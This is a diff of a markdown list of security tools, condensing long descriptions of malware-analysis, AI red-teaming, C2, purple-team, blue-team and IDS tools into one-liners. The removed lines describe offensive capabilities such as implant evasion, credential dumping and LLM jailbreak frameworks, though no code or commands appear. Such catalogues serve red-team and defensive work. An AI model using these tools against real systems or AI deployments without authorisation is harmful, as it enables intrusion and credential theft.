+- 🧫 [**FakeNet-NG**](https://github.com/mandiant/flare-fakenet-ng?utm_source=chatgpt.com) - Simulates network services to analyze malware communications.
+- 📊 [**ANY.RUN**](https://any.run/?utm_source=chatgpt.com) - Interactive online sandbox for malware analysis.
+- 🦅 [**Hybrid Analysis**](https://www.hybrid-analysis.com/?utm_source=chatgpt.com) - Cloud-based sandbox for automated malware analysis.
+- 🐍 [**FLOSS**](https://github.com/mandiant/flare-floss?utm_source=chatgpt.com) - Extracts and deobfuscates strings from malware binaries.
+- 📚 [**Awesome Malware Analysis**](https://github.com/brandonhimpfen/awesome-malware-analysis?utm_source=chatgpt.com) - Curated collection of malware analysis tools and resources.
+- 🧪 [**oletools**](https://github.com/decalage2/oletools?utm_source=chatgpt.com) - Analyzes malicious Office documents, macros, and embedded objects.
 
 ---
 
 
 ## AI & Machine Learning Security
 
-- 🧪 **[PyRIT](https://github.com/Azure/PyRIT)** - Microsoft's Python Risk Identification Toolkit for generative AI, providing a red-teaming framework with attack strategies, orchestrators, and scorers for systematically probing LLM applications for safety failures and prompt injection vulnerabilities.
-- 🎯 **[promptfoo](https://github.com/promptfoo/promptfoo)** - Open-source CLI and library for LLM evaluation and red-teaming, with 50+ vulnerability plugins covering prompt injection, jailbreaks, PII leakage, and hijacking, supporting OpenAI, Anthropic, Ollama, and custom providers with CI/CD-native YAML configuration.
-- 🛡️ **[Garak](https://github.com/NVIDIA/garak)** - NVIDIA-maintained Generative AI Red-teaming & Assessment Kit that scans LLMs for hallucinations, data leakage, prompt injection, and jailbreaks using a comprehensive probe library, now the industry-standard open-source LLM vulnerability scanner.
-- 🧬 **[Giskard](https://github.com/Giskard-AI/giskard)** - Open-source evaluation, testing, and red-teaming framework for LLM agents, including agent vulnerability scanning and RAG evaluation workflows to detect bias, performance issues, and security flaws.
-- 🧱 **[Guardrails AI](https://github.com/guardrails-ai/guardrails)** - Python framework for adding input/output guards, validators, and structured-output controls to LLM applications, with Hub checks for content policy, PII detection, and SQL injection prevention.
-- 🚦 **[NeMo Guardrails](https://github.com/NVIDIA/NeMo-Guardrails)** - NVIDIA's programmable guardrails toolkit using Colang-based policy language to define topical, safety, and action guardrails for LLM applications, supporting input, output, dialog, and retrieval rails.
-- 🔍 **[Meta Llama Prompt Guard 2](https://huggingface.co/meta-llama/Llama-Prompt-Guard-2-86M)** - Meta's prompt-injection classifier available on HuggingFace, fine-tuned from mDeBERTa with adversarial-resistant tokenization, providing binary BENIGN/MALICIOUS classification across 8 languages for local, API-free detection.
-- 🧪 **[PurpleLlama](https://github.com/meta-llama/PurpleLlama)** - Meta's open-source LLM security toolkit including Llama Guard classifiers, CodeShield for insecure code detection, and CyberSecEval for benchmarking AI safety and security.
-- 🎯 **[HarmBench](https://github.com/centerforaisafety/HarmBench)** - ICML 2024 standardized evaluation framework for automated red-teaming and robust-refusal benchmarking, providing a rigorous methodology for measuring LLM safety against adversarial attacks.
-- 🔬 **[Counterfit](https://github.com/Azure/counterfit)** - Microsoft's ML/AI penetration-testing automation tool that provides a CLI for running adversarial attacks against machine learning models, supporting evasion, poisoning, and extraction attack scenarios.
-- 🧅 **[LLM Guard](https://github.com/protectai/llm-guard)** - Protect AI's suite of input/output scanners for PII, prompt injection, toxicity, and secrets detection, retained as a historical reference for local guardrails implementation though no longer actively maintained.
-- 🛠️ **[EasyJailbreak](https://github.com/EasyJailbreak/EasyJailbreak)** - Framework for building and testing adversarial jailbreak prompts against LLMs, providing modular components for attack construction, evaluation, and defense testing.
-- 📦 **[ModelScan](https://github.com/protectai/modelscan)** - Protect AI's model file scanner that detects malicious code in serialized ML models (Pickle, H5, SavedModel), protecting against model supply chain attacks through dangerous deserialization.
-- 🏗️ **[CycloneDX ML-BOM](https://cyclonedx.org/)** - OWASP-led standard for Machine Learning Bill of Materials, stable through v1.7 (ECMA-424), providing structured SBOM output for ML artifacts to track model provenance and component dependencies.
-- 🔐 **[OpenSSF Model Signing (OMS)](https://github.com/ossf/model-signing)** - Open Source Security Foundation specification (v1.0, April 2025) for signing ML models to establish provenance and integrity, filling the signing gap for model artifacts in the AI supply chain.
-- 🧪 **[Fickling](https://github.com/trailofbits/fickling)** - Pickle file analysis and decompilation tool that achieves 100% detection of malicious pickle payloads through allowlist-based validation, critical for safely loading ML models from untrusted sources.
-- 🕵️ **[AI-UTM](https://genai.owasp.org/ai-security-solutions-landscape/)** - All-in-one platform security protection product for large models and agent applications from NSFOCUS, addressing multiple OWASP LLM Top 10 risks including prompt injection and sensitive information disclosure.
-- 🛡️ **[AI Defense (Cisco)](https://genai.owasp.org/ai-security-solutions-landscape/)** - Cisco's AI security platform providing guardrails, agent security, and supply-chain validation, including defenseclaw for static CodeGuard checks and audit observability in agentic deployments.
-- 🔍 **[weaponized-ai-scan](https://github.com/scadastrangelove/awesome-ai-security-tools)** - Open-source CLI tool that scans LLM applications for vulnerabilities including prompt injection, jailbreaks, and data leakage, providing automated security assessment for AI deployments.
-- 🎭 **[Rebuff](https://github.com/protectai/rebuff)** - Archived prompt-injection detector by Protect AI combining heuristics, LLM-based detection, vector similarity, and canary tokens, retained as a historical reference for multi-layer prompt injection defense.
-- 🧪 **[LLAMATOR](https://github.com/LLAMATOR-Core/llamator)** - Red-teaming framework for chatbots and GenAI systems, providing automated adversarial testing methodologies for conversational AI safety evaluation.
-- 📊 **[LangKit](https://github.com/whylabs/langkit)** - LLM monitoring toolkit from WhyLabs that extracts safety and security signals including jailbreak similarity, prompt-injection similarity, hallucination checks, PII patterns, toxicity, and refusal metrics for production observability.
-- 🐍 **[PIMap](https://github.com/cyberark/PIMap)** - Automated black-box prompt injection scanner described as "sqlmap for LLMs," with 8 attack modules, 33 payloads, and HTML report generation for systematic prompt injection testing.
-- 🧬 **[Vulcan](https://genai.owasp.org/ai-security-solutions-landscape/)** - LLM risk and vulnerability testing solution from AIFT enabling AI project teams to perform automatic red teaming at scale, addressing the full spectrum of OWASP LLM Top 10 risks.
+- 🧪 [**PyRIT**](https://github.com/Azure/PyRIT?utm_source=chatgpt.com) - Microsoft's framework for generative AI security testing and red teaming.
+- 🎯 [**promptfoo**](https://github.com/promptfoo/promptfoo?utm_source=chatgpt.com) - LLM evaluation and automated vulnerability testing.
+- 🛡️ [**Garak**](https://github.com/NVIDIA/garak?utm_source=chatgpt.com) - Scans LLMs for prompt injection, jailbreaks, and data leakage.
+- 🧬 [**Giskard**](https://github.com/Giskard-AI/giskard?utm_source=chatgpt.com) - Tests LLM applications, agents, and RAG security.
+- 🧱 [**Guardrails AI**](https://github.com/guardrails-ai/guardrails?utm_source=chatgpt.com) - Adds validation and security controls to LLM applications.
+- 🚦 [**NeMo Guardrails**](https://github.com/NVIDIA/NeMo-Guardrails?utm_source=chatgpt.com) - Implements safety and policy controls for AI applications.
+- 🔍 [**Meta Llama Prompt Guard 2**](https://huggingface.co/meta-llama/Llama-Prompt-Guard-2-86M?utm_source=chatgpt.com) - Detects malicious prompts and prompt injection attempts.
+- 🧪 [**PurpleLlama**](https://github.com/meta-llama/PurpleLlama?utm_source=chatgpt.com) - Meta's toolkit for AI security assessment and benchmarking.
+- 🎯 [**HarmBench**](https://github.com/centerforaisafety/HarmBench?utm_source=chatgpt.com) - Framework for evaluating LLM safety and jailbreak resistance.
+- 🔬 [**Counterfit**](https://github.com/Azure/counterfit?utm_source=chatgpt.com) - Automates adversarial security testing of machine learning models.
+- 🧅 [**LLM Guard**](https://github.com/protectai/llm-guard?utm_source=chatgpt.com) - Input/output security scanners for LLM applications.
+- 🛠️ [**EasyJailbreak**](https://github.com/EasyJailbreak/EasyJailbreak?utm_source=chatgpt.com) - Framework for testing LLM jailbreak vulnerabilities.
+- 📦 [**ModelScan**](https://github.com/protectai/modelscan?utm_source=chatgpt.com) - Detects malicious code in serialized machine learning models.
+- 🏗️ [**CycloneDX ML-BOM**](https://cyclonedx.org/?utm_source=chatgpt.com) - Standard for tracking ML model components and dependencies.
+- 🔐 [**OpenSSF Model Signing**](https://github.com/ossf/model-signing?utm_source=chatgpt.com) - Protects ML model integrity and verifies provenance.
+- 🧪 [**Fickling**](https://github.com/trailofbits/fickling?utm_source=chatgpt.com) - Analyzes Python Pickle files for malicious payloads.
+- 🕵️ [**AI-UTM**](https://genai.owasp.org/ai-security-solutions-landscape/?utm_source=chatgpt.com) - AI security platform for protecting LLMs and agent applications.
+- 🛡️ [**AI Defense (Cisco)**](https://genai.owasp.org/ai-security-solutions-landscape/?utm_source=chatgpt.com) - AI security platform for guardrails and agent protection.
+- 🔍 [**weaponized-ai-scan**](https://github.com/scadastrangelove/awesome-ai-security-tools?utm_source=chatgpt.com) - AI security scanning tools for identifying LLM vulnerabilities.
+- 🎭 [**Rebuff**](https://github.com/protectai/rebuff?utm_source=chatgpt.com) - Archived framework for detecting prompt injection attacks.
+- 🧪 [**LLAMATOR**](https://github.com/LLAMATOR-Core/llamator?utm_source=chatgpt.com) - Automated red-teaming framework for conversational AI.
+- 📊 [**LangKit**](https://github.com/whylabs/langkit?utm_source=chatgpt.com) - Monitors LLM security, toxicity, PII, and prompt injection.
+- 🐍 [**PIMap**](https://github.com/cyberark/PIMap?utm_source=chatgpt.com) - Automated black-box prompt injection testing tool.
+- 🧬 [**Vulcan**](https://genai.owasp.org/ai-security-solutions-landscape/?utm_source=chatgpt.com) - Automated red-teaming and vulnerability assessment for LLMs.
 
 ---
 
 
-## Red Team / Offensive
+## Red Team / Adversary Simulation
 
-- 🎯 **[Cobalt Strike](https://www.cobaltstrike.com/)** - The industry-standard commercial adversary simulation framework, providing Beacon payloads, Malleable C2 profiles, and a comprehensive post-exploitation toolkit for red team operations.
-- 🦅 **[Sliver](https://github.com/BishopFox/sliver)** - Open-source cross-platform adversary emulation framework by BishopFox, with implants supporting C2 over mTLS, WireGuard, HTTP(S), and DNS, dynamically compiled with per-binary asymmetric encryption keys. Features include dynamic code generation, compile-time obfuscation, multiplayer mode, staged/stageless payloads, procedurally generated C2 over HTTP(S), in-memory .NET assembly execution, and COFF/BOF in-memory loader.
-- 🐺 **[Havoc](https://github.com/HavocFramework/Havoc)** - Open-source post-exploitation C2 framework first released in October 2022 by C5pider, with proprietary endpoint implants called Demons generated as executables, DLLs, or shellcode communicating over HTTP(S) or SMB. Supports token impersonation, process injection, DLL side-loading, sleep obfuscation techniques including Ekko, Foliage, and WaitForSingleObjectEx, and MITRE ATT&CK-mapped modules.
-- 🧩 **[Mythic](https://github.com/its-a-feature/Mythic)** - Collaborative, cross-platform C2 framework with plug-and-play architecture allowing teams to add payload types, communication profiles, and translation services without rebuilding the core server. Tracks payload, build parameters, C2 configuration, loaded command versions, issuing operator, task references, artifacts, credentials, files, comments, and responses that form an operation, with MITRE ATT&CK mappings propagated into tasks and exposed in matrix and Navigator views.
-- 🎯 **[Brute Ratel C4](https://bruteratel.com/)** - Commercial adversary simulation framework active since 2020, featuring Badger payloads, EDR evasion, syscall-only execution, DNS over HTTPS, indirect syscalls, built-in debugger for detecting EDR userland hooks, and MITRE graph integration. Licensed at $2500/year per user, with cracked copies abused by threat actors including ALPHV/BlackCat.
-- 🦅 **[Nighthawk](https://www.nighthawkc2.io/)** - MDSec's commercial C2 framework featuring groundbreaking memory hiding that masks all inactive pages even during interactive execution, exposing only approximately 2% of the codebase in plaintext memory at any given moment. Includes Python API, JSON RPC web service, and Nighthawk Labs with automation tools, custom C2 methods, and open agents.
-- ⚡ **[Empire](https://github.com/EmpireProject/Empire)** - PowerShell and Python post-exploitation framework providing agents and modules for credential theft, lateral movement, persistence, and exfiltration, with extensive MITRE ATT&CK technique coverage.
-- 🐍 **[Covenant](https://github.com/cobbr/Covenant)** - Collaborative .NET C2 framework for red teamers providing a Swagger-documented REST API for managing listeners, launchers, grunts, and tasks, with HTTP/HTTPS listeners and binary/PowerShell launchers. Note: versions 0.6 and earlier contain CVE-2026-92717, a critical authentication bypass via the CovenantHub SignalR hub.
-- 🧪 **[Foojank](https://github.com/foohq/foojank)** - Open-source C2 framework built on NATS for red team and purple team engagements, providing customizable C2 transport over TCP and WebSockets, built-in file storage for payload distribution and data exfiltration, and observability into agent activity and C2 messaging.
-- 🎭 **[Metasploit Framework](https://www.metasploit.com/)** - The world's most used penetration testing framework, providing exploit modules, payloads, encoders, and post-exploitation modules for adversary simulation and vulnerability validation.
-- 🔧 **[Impacket](https://github.com/fortra/impacket)** - Collection of Python classes for working with network protocols, widely used for lateral movement via SMB, MSRPC, DCOM, WMI, and Kerberos, with detectable network signatures and log artifacts for defenders to study.
-- 🦊 **[Rubeus](https://github.com/GhostPack/Rubeus)** - C# toolset for raw Kerberos interaction and abuse, supporting Kerberoasting, AS-REP Roasting, ticket manipulation, and delegation abuse, leaving detectable events such as 4769 and 4768 with specific encryption types.
-- 🔑 **[Mimikatz](https://github.com/gentilkiwi/mimikatz)** - The most well-known Windows credential extraction tool, capable of extracting plaintext passwords, NTLM hashes, and Kerberos tickets from LSASS memory, with countermeasures including Credential Guard, RunAsPPL, and Sysmon Event ID 10.
+- 🎯 [**Cobalt Strike**](https://www.cobaltstrike.com/?utm_source=chatgpt.com) - Commercial framework for adversary simulation and red team operations.
+- 🦅 [**Sliver**](https://github.com/BishopFox/sliver?utm_source=chatgpt.com) - Open-source cross-platform command-and-control (C2) framework.
+- 🐺 [**Havoc**](https://github.com/HavocFramework/Havoc?utm_source=chatgpt.com) - Open-source post-exploitation and C2 framework.
+- 🧩 [**Mythic**](https://github.com/its-a-feature/Mythic?utm_source=chatgpt.com) - Collaborative, modular C2 framework for red team operations.
+- 🎯 [**Brute Ratel C4**](https://bruteratel.com/?utm_source=chatgpt.com) - Commercial adversary simulation and security testing framework.
+- 🦅 [**Nighthawk**](https://www.nighthawkc2.io/?utm_source=chatgpt.com) - Commercial C2 framework for advanced adversary emulation.
+- ⚡ [**Empire**](https://github.com/EmpireProject/Empire?utm_source=chatgpt.com) - PowerShell and Python framework for post-exploitation testing.
+- 🐍 [**Covenant**](https://github.com/cobbr/Covenant?utm_source=chatgpt.com) - Collaborative .NET-based C2 framework.
+- 🧪 [**Foojank**](https://github.com/foohq/foojank?utm_source=chatgpt.com) - Open-source C2 framework built on NATS.
+- 🎭 [**Metasploit Framework**](https://www.metasploit.com/?utm_source=chatgpt.com) - Penetration testing framework for exploit development and vulnerability validation.
+- 🔧 [**Impacket**](https://github.com/fortra/impacket?utm_source=chatgpt.com) - Python library for network protocol testing and security assessments.
+- 🦊 [**Rubeus**](https://github.com/GhostPack/Rubeus?utm_source=chatgpt.com) - C# toolkit for Kerberos security testing.
+- 🔑 [**Mimikatz**](https://github.com/gentilkiwi/mimikatz?utm_source=chatgpt.com) - Windows credential analysis and security testing tool.
 
 ---
 
 
 ## Purple Team
 
-- 🎯 **[Atomic Red Team](https://github.com/redcanaryco/atomic-red-team)** - Red Canary's library of small, focused test scripts mapped directly to MITRE ATT&CK techniques, enabling rapid validation of detection coverage with self-contained, reversible, and cross-platform atomic tests. Each test runs with a single command, includes cleanup steps, and supports Windows, macOS, Linux, and cloud environments, making it the de facto standard for purple team exercises and detection engineering regression testing.
-- 🏗️ **[MITRE Caldera](https://github.com/mitre/caldera)** - Automated adversary emulation platform originally developed by MITRE and now an Apache Incubating project, providing a modular framework for modeling, scripting, and executing adversary behavior through adversary profiles mapped to real threat groups (APT3, APT29, etc.). Unlike Atomic Red Team's individual technique execution, Caldera chains techniques into realistic attack scenarios with autonomous decision-making, a C2 server, agent-based execution, plugin ecosystem (Stockpile for techniques, Compass for ATT&CK visualization), and a Response plugin for blue team automated defensive action testing. MITRE contributed Caldera to the Apache Software Foundation in May 2026 to expand open collaboration under vendor-neutral governance.
-- 📊 **[VECTR](https://vectr.io/)** - Security Risk Advisors' platform for tracking and reporting purple team exercises, mapping results by ATT&CK technique and generating coverage score reports usable by both leadership and technical teams. VECTR facilitates tracking of red and blue team testing activities and is commonly paired with Invoke-AtomicRedTeam for scenario execution.
-- ☁️ **[Stratus Red Team](https://stratus-red-team.cloud/)** - Datadog's cloud-focused attack simulation tool described as "Atomic Red Team, but for cloud," enabling granular detonation of offensive techniques against live AWS, Azure, GCP, Kubernetes, and Amazon EKS environments. Each technique uses Terraform to transparently manage prerequisites, with warm-up, detonate, revert, and cleanup phases for repeatable testing of cloud detection rules. Stratus Red Team is designed for use against sandbox cloud accounts and is widely adopted for validating cloud security controls and detection coverage.
-- 🧪 **[SimRun](https://github.com/IBM/simrun)** - IBM's attack simulation platform for detection engineering that detonates attacks, verifies expected SIEM alerts actually fire, and measures exactly which detection rules are exercised versus blind spots. First-class connectors for AWS, GCP, Azure, and Kubernetes, with PostgreSQL persistence, scheduled runs, web UI, REST API, and a pack ecosystem that can wrap Stratus Red Team or author custom simulations. Coverage view pulls live Elastic detection rules and reports covered-rules percentage, answering the question CI never could: which rules does a scenario actually test.
-- 🛠️ **[TTPForge](https://github.com/facebookincubator/TTPForge)** - Meta's cyber attack simulation platform built by Red, Blue, and Purple security teams, promoting purple teaming by automating attacker TTPs in a powerful YAML format. Helps blue teams measure detection and response capabilities through high-fidelity simulations, and helps red teams improve ROI by packaging attacks as automated, repeatable simulations. Includes the ForgeArmory repository as an arsenal of attacker TTPs, with CLI commands for listing, showing, and running TTPs with argument passing.
-- ✅ **[Validato](https://validato.io/)** - Commercial Adversarial Exposure Validation (AEV) platform that performs continuous security control validation using TTPs from MITRE ATT&CK. Tests detection capabilities (whether logs are correctly configured and reaching SIEM) and protective controls (whether endpoint security is configured to block threats), with guided remediation steps and export mapping to NIST 800-53, NIST CSF, ISO 27001, CIS, and NCSC CAF. A Gartner Peer Insights reviewer described it as "a valuable tool for serious cyber defenders" used for simulating malware techniques from MITRE ATT&CK against endpoint protection.
-- 🔧 **[SentinelX](https://pypi.org/project/sentinelx/)** - Modular, production-ready CLI framework for authorized security testing, defensive validation, and Purple Team simulations, built for Kali Linux and Termux with dedicated Red, Blue, and Purple Team workflows. Purple Team module provides attack-to-detection correlation, automatic validation of whether simulated attacks are captured in system logs, and cumulative session reporting with high-fidelity PDF generation and MITRE ATT&CK mapping.
-- ⚙️ **[purpleteam (Go package)](https://pkg.go.dev/github.com/KKloudTarus/synapse-ce@v0.2.1/internal/usecase/purpleteam)** - Orchestrates governed adversary-emulation runs and turns them into purple-team coverage, joining expected detections against detections that actually fired and persisting the coverage dashboard. Uses a no-host SimulationExecutor so the governed flow (admission, blast-radius, evidence) runs end-to-end without touching a host, making coverage measurement honest and testable.
-- 🎯 **[Invoke-AtomicRedTeam](https://github.com/redcanaryco/invoke-atomicredteam)** - PowerShell module for executing Atomic Red Team tests, automating standardized, reproducible execution of 1,000+ ATT&CK techniques from a PowerShell console. Documentation is well-organized with clear instructions for installation, execution, and logging, though the wiki format is less polished than Read the Docs.
-- 📚 **[Practical Purple Teaming (Book)](https://ebooks.mpdl.mpg.de/ebooks/Record/EB002363926/Description)** - Comprehensive guide to designing purple team exercises that produce measurable improvements, covering adversary emulation with Atomic Red Team, MITRE Caldera, and Mythic, telemetry collection and coverage analysis using open source platforms, lab automation with Splunk's Attack Range, and building a sustainable cross-functional purple teaming function.
-- 🐉 **[Kali Autopilot](https://www.kali.org/tools/kali-autopilot/)** - Tool from Kali Linux for developing automatic attack scripts for red and purple teaming, primarily intended for creating scripts that attack vulnerable machines in the Kali Purple platform for detection and response training.
+- 🎯 [**Atomic Red Team**](https://github.com/redcanaryco/atomic-red-team?utm_source=chatgpt.com) - ATT&CK-mapped tests for validating security detections.
+- 🏗️ [**MITRE Caldera**](https://github.com/mitre/caldera?utm_source=chatgpt.com) - Automated adversary emulation and attack simulation platform.
+- 📊 [**VECTR**](https://vectr.io/?utm_source=chatgpt.com) - Tracks purple team exercises and measures detection coverage.
+- ☁️ [**Stratus Red Team**](https://stratus-red-team.cloud/?utm_source=chatgpt.com) - Simulates cloud attacks to validate security controls.
+- 🧪 [**SimRun**](https://github.com/IBM/simrun?utm_source=chatgpt.com) - Automates attack simulations and validates SIEM detection rules.
+- 🛠️ [**TTPForge**](https://github.com/facebookincubator/TTPForge?utm_source=chatgpt.com) - YAML-based framework for automated adversary TTP simulations.
+- ✅ [**Validato**](https://validato.io/?utm_source=chatgpt.com) - Continuously validates security controls and detection capabilities.
+- 🔧 [**SentinelX**](https://pypi.org/project/sentinelx/?utm_source=chatgpt.com) - Framework for security testing and MITRE ATT&CK-based purple team simulations.
+- ⚙️ [**purpleteam (Go package)**](https://pkg.go.dev/github.com/KKloudTarus/synapse-ce@v0.2.1/internal/usecase/purpleteam?utm_source=chatgpt.com) - Measures adversary simulation and detection coverage.
+- 🎯 [**Invoke-AtomicRedTeam**](https://github.com/redcanaryco/invoke-atomicredteam?utm_source=chatgpt.com) - PowerShell module for executing Atomic Red Team tests.
+- 📚 [**Practical Purple Teaming**](https://ebooks.mpdl.mpg.de/ebooks/Record/EB002363926/Description?utm_source=chatgpt.com) - Book covering adversary emulation, detection engineering, and purple team operations.
+- 🐉 [**Kali Autopilot**](https://www.kali.org/tools/kali-autopilot/?utm_source=chatgpt.com) - Automates attack scenarios for red and purple team training.
 
 ---
 
 
 ## Blue Team / Defense
 
-- 🧠 **[Wazuh](https://wazuh.com/)** - Open-source security platform that unifies SIEM and XDR capabilities, providing log analysis, intrusion detection, file integrity monitoring, vulnerability detection, and incident response across endpoints and cloud workloads. Recognized as Best SIEM of 2023 by SC Awards and widely adopted by virtual SOC providers for 24/7 monitoring and compliance.
-- 📡 **[Security Onion](https://securityonion.net/)** - Free and open platform for threat hunting, enterprise security monitoring, and log management, bundling Zeek, Suricata, YARA, and Elasticsearch into a cohesive detection pipeline for network, endpoint, and application visibility.
-- 🔍 **[Zeek](https://zeek.org/)** - Powerful network analysis framework that produces high-fidelity transaction logs, serving as a core data source for detection engineering and network security monitoring in blue team pipelines.
-- 🛡️ **[Suricata](https://suricata.io/)** - High-performance Network IDS, IPS, and NSM engine using multi-threading for real-time threat detection and deep packet inspection, commonly paired with Zeek in Security Onion deployments.
-- 🎯 **[YARA](https://virustotal.github.io/yara/)** - Pattern matching tool for malware identification and classification, essential for file analysis and detection rule creation in blue team workflows.
-- 📊 **[Splunk](https://www.splunk.com/)** - Industry-leading SIEM platform for centralized log ingestion, correlation, and detection engineering, widely deployed in enterprise SOC environments and DoD-style blue team labs.
-- 🏗️ **[DoD Blue Team Network Lab](https://github.com/arisharazakhan-cpu/dod-blue-team-network-lab)** - End-to-end virtualized blue team lab simulating DoD-style enterprise defense, including pfSense firewall, VLAN segmentation, Windows Server AD, IDS/IPS, SIEM (Splunk), STIG-aligned hardening scripts, and adversary emulation with detection validation.
-- 🔬 **[RedSentinel](https://pypi.org/project/redsentinel/)** - AI-assisted defensive security assessment framework that orchestrates tools like Nmap, Nikto, and WhatWeb, normalizes output, enriches findings with risk context, and generates professional remediation plans — designed for blue teams, SOC analysts, and security students with no exploitation capabilities.
-- ⚙️ **[SentinelOps](https://github.com/USH3R/BLUETEAM.-SentinelOps.-Defense-Detection-System-Dashboard)** - Lightweight defensive security platform that ingests system and network logs to detect brute-force attempts, anomalous logins, and misuse patterns in real time, generating actionable alerts and structured incident timelines with PDF/HTML report generation.
-- 📚 **[Blue Team Tools (Pluralsight)](https://www.pluralsight.com/paths/blue-team-tools)** - 34-course learning path covering network analysis, OS analysis, infrastructure analysis, file analysis, application analysis, incident management, and threat intelligence using MITRE ATT&CK and Shield frameworks to identify tooling gaps and fill them with open-source solutions.
-- 🧪 **[Blue Team Tools: Defense against Adversary Activity](https://www.pluralsight.com/courses/blue-team-tools-defense-adversary-activity-mitre)** - Course focused on leveraging MITRE ATT&CK and Shield for a 360-degree view of attack scenarios, analyzing organizational tooling gaps, and integrating open-source blue team tools into enterprise security strategy.
-- 🔧 **[SharpHound / BloodHound](https://github.com/BloodHoundAD/BloodHound)** - Dual-use Active Directory attack path mapping tools that defenders can run in controlled settings to identify excessive privileges, unconstrained delegation, and overexposed accounts before attackers exploit them.
-- 🕵️ **[Mimikatz](https://github.com/gentilkiwi/mimikatz)** - Credential extraction tool that defenders use in lab environments to validate whether LSA protection and Credential Guard are properly configured to prevent credential dumping.
-- 🔐 **[Credential Guard](https://learn.microsoft.com/en-us/windows/security/identity-protection/credential-guard/)** - Windows security feature that isolates LSASS secrets using virtualization-based security, making credential extraction significantly harder and serving as a key blue team defensive control.
-- 📋 **[LAPS (Local Administrator Password Solution)](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-overview)** - Microsoft solution for managing local administrator passwords on domain-joined computers, enforcing unique passwords and limiting lateral movement opportunities.
+- 🧠 [**Wazuh**](https://wazuh.com/?utm_source=chatgpt.com) - Open-source SIEM and XDR platform for threat detection and incident response.
+- 📡 [**Security Onion**](https://securityonion.net/?utm_source=chatgpt.com) - Platform for network security monitoring, threat hunting, and log analysis.
+- 🔍 [**Zeek**](https://zeek.org/?utm_source=chatgpt.com) - Network analysis framework for security monitoring and threat detection.
+- 🛡️ [**Suricata**](https://suricata.io/?utm_source=chatgpt.com) - Network IDS/IPS engine for real-time threat detection.
+- 🎯 [**YARA**](https://virustotal.github.io/yara/?utm_source=chatgpt.com) - Pattern-matching tool for malware identification and classification.
+- 📊 [**Splunk**](https://www.splunk.com/?utm_source=chatgpt.com) - SIEM platform for centralized log analysis and security monitoring.
+- 🏗️ [**DoD Blue Team Network Lab**](https://github.com/arisharazakhan-cpu/dod-blue-team-network-lab?utm_source=chatgpt.com) - Virtual lab for enterprise defense, SIEM, IDS/IPS, and network security.
+- 🔬 [**RedSentinel**](https://pypi.org/project/redsentinel/?utm_source=chatgpt.com) - AI-assisted defensive security assessment and reporting framework.
+- ⚙️ [**SentinelOps**](https://github.com/USH3R/BLUETEAM.-SentinelOps.-Defense-Detection-System-Dashboard?utm_source=chatgpt.com) - Defensive platform for log monitoring, anomaly detection, and incident reporting.
+- 📚 [**Blue Team Tools (Pluralsight)**](https://www.pluralsight.com/paths/blue-team-tools?utm_source=chatgpt.com) - Learning path covering blue team tools and security operations.
+- 🧪 [**Blue Team Tools: Defense against Adversary Activity**](https://www.pluralsight.com/courses/blue-team-tools-defense-adversary-activity-mitre?utm_source=chatgpt.com) - Course on MITRE ATT&CK and defensive security strategies.
+- 🔧 [**SharpHound / BloodHound**](https://github.com/BloodHoundAD/BloodHound?utm_source=chatgpt.com) - Active Directory attack path analysis for identifying security weaknesses.
+- 🕵️ [**Mimikatz**](https://github.com/gentilkiwi/mimikatz?utm_source=chatgpt.com) - Credential analysis tool for validating Windows credential protections.
+- 🔐 [**Credential Guard**](https://learn.microsoft.com/en-us/windows/security/identity-protection/credential-guard/?utm_source=chatgpt.com) - Windows feature that protects credentials using virtualization-based security.
+- 📋 [**LAPS**](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-overview?utm_source=chatgpt.com) - Manages unique local administrator passwords to reduce lateral movement risks.
 
 ---
 
@@ -973,172 +969,120 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 
 ## Intrusion Detection & Prevention
 
-- 🛡️ **[Snort](https://www.snort.org/)** - The world's most widely deployed open-source IDS/IPS, combining signature, protocol, and anomaly-based inspection. Snort 3 introduces a Lua-based configuration language, modular detection engine, and enhanced protocol inspection including IPv6, HTTP/2, and TLS 1.3. Achieves the highest throughput in academic benchmarks (987,966 PPS for ICMP) and the highest detection precision (0.91) in comparative studies, though Talos rules for full coverage are paid ($1,500-$12,000/year).
-- ⚡ **[Suricata](https://suricata.io/)** - High-performance Network IDS, IPS, and NSM engine owned by the Open Information Security Foundation (OISF). Natively multithreaded for 10+ Gbps networks, with free ET Open ruleset (125,000+ rules, 15-minute updates), native JSON/EVE output for easy SIEM integration, OT/ICS protocol support (Modbus, DNP3), and conditional PCAP for forensic analysis. Suricata consistently outperformed Snort in scalability, resource efficiency, and detection accuracy in SME-focused studies, though its precision is slightly lower (0.86 vs. 0.91) and RAM requirements are higher.
-- 🔍 **[Zeek](https://zeek.org/)** - Powerful network analysis framework that produces high-fidelity transaction logs rather than traditional alerts, serving as the evidence standard for network security monitoring. Unlike signature-based IDS, Zeek focuses on behavioral analysis and protocol parsing, making it ideal for threat hunting and forensic investigations alongside Snort or Suricata.
-- 🏠 **[OSSEC](https://www.ossec.net/)** - Open-source host-based intrusion detection system (HIDS) performing log analysis, file integrity checking, rootkit detection, and active response across Linux, Windows, macOS, and Solaris. A central manager collects data from agents and runs them through ~1,500 rules to detect brute-force attempts, privilege escalation, and malware persistence, with active response capabilities including firewall blocking and account lockout.
-- 🏠 **[Samhain](https://launchpad.net/ubuntu/stonking/+source/samhain)** - Open-source multiplatform HIDS providing file integrity checking, log file monitoring and analysis, rootkit detection, port monitoring, detection of rogue SUID executables, and hidden process detection. Designed to monitor multiple hosts with potentially different operating systems, providing centralized logging and maintenance.
-- 🧠 **[Splunk](https://www.splunk.com/)** - AI-driven anomaly detection and IPS traffic analyzer with automated intrusion remediation capabilities. The 2026 Cisco acquisition deepened integration with Splunk Enterprise Security and Cisco's broader portfolio, including ThousandEyes for network path context and Cisco AI Defense for agentic AI threat detection, making it a more complete SOC platform.
-- 🎯 **[Palo Alto Networks IPS](https://www.paloaltonetworks.com/)** - Signature, anomaly, and policy-based IPS delivered as part of Advanced Threat Protection within the Next-Generation Firewall platform. Classifies all traffic including encrypted traffic by application, function, user, and content before applying threat prevention policies, with Unit 42 threat intelligence feeding signatures. More customizable than Cisco or Fortinet alternatives but with higher complexity and total cost of ownership.
